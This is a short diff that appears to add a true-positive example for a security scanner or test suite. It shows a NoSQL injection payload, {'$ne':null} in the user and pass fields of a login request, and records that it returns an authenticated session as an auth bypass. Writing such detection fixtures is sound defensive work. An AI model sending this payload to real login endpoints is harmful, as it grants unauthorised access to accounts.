@@ -1,0 +1,4 @@
+POST /login {"user":{"$ne":null},"pass":{"$ne":null}} -> 200 and an authenticated session (operator changed the query)
+
+--- TP SHAPE ---
+the injected $ne operator changed the query to match any record and returned an authenticated session (auth bypass), benignly.
